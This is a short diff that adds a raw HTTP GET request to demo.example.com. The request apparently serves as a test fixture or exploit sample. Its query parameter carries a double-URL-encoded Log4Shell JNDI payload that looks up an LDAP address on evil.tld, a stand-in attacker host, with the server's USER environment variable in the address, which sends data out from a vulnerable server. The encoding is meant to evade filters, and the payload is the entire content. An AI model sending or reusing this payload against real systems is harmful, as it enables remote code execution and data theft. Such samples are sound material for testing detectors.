@@ -1,0 +1,4 @@
+GET /a?page=%2524%257Bjndi%253Aldap%253A%252F%252F%2524%257Benv%253AUSER%257D.evil.tld%252Fa%257D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
